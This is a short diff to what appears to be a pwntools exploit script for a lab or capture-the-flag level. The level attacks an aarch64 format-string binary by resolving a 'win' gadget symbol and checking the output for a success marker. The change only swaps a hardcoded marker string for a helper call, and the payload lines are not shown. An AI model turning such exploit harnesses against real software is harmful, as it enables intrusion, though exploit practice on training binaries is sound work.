@@ -2,6 +2,8 @@
 
 from .common import *  # noqa: F401,F403
 
+from . import marker as stage_marker
+
 def run_level5() -> bool:
     elf = ELF("./hello_aarch64_fmt", checksec=False)
     win_off = elf.symbols["gadget_exec_cmd_lv5"]
@@ -24,7 +26,7 @@ def run_level5() -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-300:])
-        return "PWNED_AARCH64_LV5" in out
+        return stage_marker(5) in out
     return False
 
 
